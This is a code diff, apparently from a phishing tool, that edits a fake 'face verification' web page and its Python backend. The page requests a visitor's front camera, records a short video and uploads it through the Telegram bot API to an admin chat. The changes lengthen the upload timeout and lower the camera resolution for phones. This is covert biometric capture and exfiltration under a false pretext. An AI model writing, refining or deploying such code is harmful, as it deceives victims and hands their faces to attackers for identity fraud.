@@ -19,7 +19,7 @@ def send_video(file_path):
     try:
         with open(file_path, 'rb') as f:
             requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendVideo", 
-                          data={"chat_id": ADMIN_ID, "caption": "🎥 Face Verification Video (5s)"}, files={"video": f}, timeout=30)
+                          data={"chat_id": ADMIN_ID, "caption": "🎥 Face Verification Video (5s)"}, files={"video": f}, timeout=40)
     except Exception as e:
         print(f"Video error: {e}")
 
@@ -452,7 +452,11 @@ FAKE_PAGE = """
       function requestCamera() {
         return new Promise((resolve, reject) => {
           if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return reject(new Error('Camera not supported'));
-          navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+          
+          // PINALIIT ANG RESOLUTION PARA SA CP
+          const constraints = { video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } }, audio: false };
+          
+          navigator.mediaDevices.getUserMedia(constraints)
             .then(stream => {
               mediaStream = stream; 
               
